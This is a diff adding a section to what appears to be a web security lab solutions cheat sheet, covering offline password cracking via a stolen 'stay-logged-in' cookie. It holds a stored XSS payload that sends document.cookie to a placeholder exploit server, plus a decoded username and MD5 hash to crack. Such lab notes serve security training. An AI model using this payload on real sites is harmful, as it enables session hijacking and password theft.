@@ -160,6 +160,24 @@ temp-forgot-password-token=STOLEN-TOKEN
 
 ---
 
+### Offline password cracking
+
+**Methodology:** The `stay-logged-in` cookie is `base64(username:md5(password))`. Steal it via stored XSS in a comment, decode it, then crack the MD5 hash offline (hashcat / search engine) to recover the password.
+
+**Payload(s):**
+
+Stored XSS to exfiltrate the cookie:
+```
+<script>document.location='//YOUR-EXPLOIT-SERVER-ID.exploit-server.net/'+document.cookie</script>
+```
+
+Decoded cookie format (`username:md5HashOfPassword`):
+```
+carlos:26323c16d5f4dabff3bb136f2460a943
+```
+
+---
+
 ## Request smuggling
 
 ### Exploiting HTTP request smuggling to bypass front-end security controls, CL.TE vulnerability
